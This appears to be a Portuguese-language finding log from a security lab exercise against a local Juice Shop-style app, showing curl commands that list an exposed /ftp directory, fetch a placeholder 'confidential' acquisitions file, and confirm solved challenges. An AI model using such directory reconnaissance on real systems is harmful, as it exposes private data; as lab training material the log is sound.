@@ -1,0 +1,75 @@
+# JS-03 — Documento confidencial exposto em /ftp (http://127.0.0.1:3000) — 2026-11-28 05:52:59 UTC
+# Categoria: Sensitive Data Exposure | Desafio 'Confidential Document' (1 estrela, confirmado)
+# Pista: robots.txt revelou 'Disallow: /ftp' (recon JS-01).
+# ============================================================================
+
+## 1) Arquivos listados em /ftp (extraídos do HTML da listagem)
+$ curl -s http://127.0.0.1:3000/ftp | grep -oE ... (nomes de arquivo)
+.
+ftp
+ftp/acquisitions.md
+ftp/announcement_encrypted.md
+ftp/coupons_2013.md.bak
+ftp/eastere.gg
+ftp/encrypt.pyc
+ftp/incident-support.kdbx
+ftp/legal.md
+ftp/package-lock.json.bak
+ftp/package.json.bak
+ftp/quarantine
+ftp/suspicious_errors.yml
+
+
+## 2) ACHADO — baixar o documento confidencial (full req/resp)
+$ curl -s -i http://127.0.0.1:3000/ftp/acquisitions.md
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Accept-Ranges: bytes
+Cache-Control: public, max-age=0
+Last-Modified: Thu, 19 Nov 2026 22:45:02 GMT
+ETag: W/"38d-1a1f5fc19b0"
+Content-Type: text/markdown; charset=UTF-8
+Content-Length: 909
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 05:53:03 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+# Planned Acquisitions
+
+> This document is confidential! Do not distribute!
+
+Our company plans to acquire several competitors within the next year.
+This will have a significant stock market impact as we will elaborate in
+detail in the following paragraph:
+
+Lorem ipsum dolor sit amet, consetetur sadipscing elitr, sed diam nonumy
+eirmod tempor invidunt ut labore et dolore magna aliquyam erat, sed diam
+voluptua. At vero eos et accusam et justo duo dolores et ea rebum. Stet
+clita kasd gubergren, no sea takimata sanctus est Lorem ipsum dolor sit
+amet. Lorem ipsum dolor sit amet, consetetur sadipscing elitr, sed diam
+nonumy eirmod tempor invidunt ut labore et dolore magna aliquyam erat,
+sed diam voluptua. At vero eos et accusam et justo duo dolores et ea
+rebum. Stet clita kasd gubergren, no sea takimata sanctus est Lorem
+ipsum dolor sit amet.
+
+Our shareholders will be excited. It's true. No fake news.
+
+
+## 3) Confirmação independente pelo app: status 'solved' dos 3 desafios
+$ curl -s http://127.0.0.1:3000/api/Challenges  → filtrando Login Admin / View Basket / Confidential Document
+  File "<string>", line 7
+    print(f"  - {c[\"name\"]}: solved={c.get(\"solved\")} | {c.get(\"difficulty\")} estrela(s) | {c.get(\"category\")}")
+                    ^
+SyntaxError: unexpected character after line continuation character
+
+# fim 2026-11-28 05:53:03 UTC
+
+## 3b) Confirmação independente pelo app: status 'solved' dos 3 desafios — 2026-11-28 05:53:27 UTC
+  - Confidential Document: solved=True | 1 estrela(s) | Sensitive Data Exposure
+  - Login Admin: solved=True | 2 estrela(s) | Injection
+  - View Basket: solved=True | 2 estrela(s) | Broken Access Control
